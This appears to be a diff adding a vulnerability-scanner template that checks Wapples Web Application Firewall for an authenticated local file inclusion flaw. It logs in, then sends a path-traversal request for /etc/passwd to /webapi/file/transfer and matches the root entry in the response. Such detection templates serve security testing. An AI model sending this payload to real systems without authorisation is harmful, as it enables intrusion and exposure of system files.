@@ -1,0 +1,36 @@
+id: wapples-firewall-lfi
+info:
+  name: Wapples Web Application Firewall - Local File Inclusion
+  severity: high
+  tags:
+  - wapples
+  - firewall
+  - lfi
+  - authenticated
+  - vuln
+requests:
+- raw:
+  - 'POST /webapi/auth HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Content-Type: application/x-www-form-urlencoded
+
+
+    id={{username}}&password={{password}}
+
+    '
+  - 'GET /webapi/file/transfer?name=/../../../../../../../../etc/passwd&type=db_backup HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Content-Type: application/x-www-form-urlencoded
+
+    '
+  matchers-condition: or
+  matchers:
+  - type: regex
+    part: body
+    condition: or
+    regex:
+    - root:[x*]:0:0
